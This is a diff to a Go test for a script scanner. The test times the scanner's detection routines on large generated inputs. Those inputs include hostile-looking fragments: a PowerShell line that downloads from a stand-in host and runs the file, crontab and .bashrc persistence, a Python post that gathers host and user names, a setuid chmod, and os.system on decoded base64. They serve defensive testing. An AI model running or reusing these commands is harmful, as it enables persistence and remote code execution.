@@ -71,6 +71,12 @@ var flowShapes = map[string]struct {
 	"many lines that end with a backtick": {"a.ps1", func(n int) string {
 		return "$f = 'a.exe'\niwr https://x.example/a " + fill("-Header x `\n", n) + "-OutFile $f\n& $f\n"
 	}},
+	"many places that start again": {"a.sh", func(n int) string { return fill("crontab -l; echo x >> ~/.bashrc; systemctl enable a\n", n) }},
+	"many host facts": {"a.py", func(n int) string {
+		return "import requests\nrequests.post(U)\n" + fill("socket.gethostname() getpass.getuser() ", n)
+	}},
+	"many markers with a long line": {"a.sh", func(n int) string { return fill("crontab "+strings.Repeat("x", 300)+"\n", n) }},
+	"many blocks of a document":     {"SKILL.md", func(n int) string { return fill("```sh\nchmod 4755 f\n```\n", n) }},
 	"many functions": {"a.py", func(n int) string {
 		return "import os\n" + fill("def f(a):\n    os.system(a)\n", n) + "f(base64.b64decode(S))\n"
 	}},
@@ -87,6 +93,7 @@ func flowTime(file, text string) time.Duration {
 	for i := 0; i < 3; i++ {
 		start := time.Now()
 		flowFindings("skill/"+file, []byte(text), "skill script", r)
+		behaviorFindings("skill/"+file, []byte(text), "skill script", r)
 		best = min(best, time.Since(start))
 		if best > 200*time.Millisecond { // a long run is not made noisy by a pause of a few milliseconds
 			break
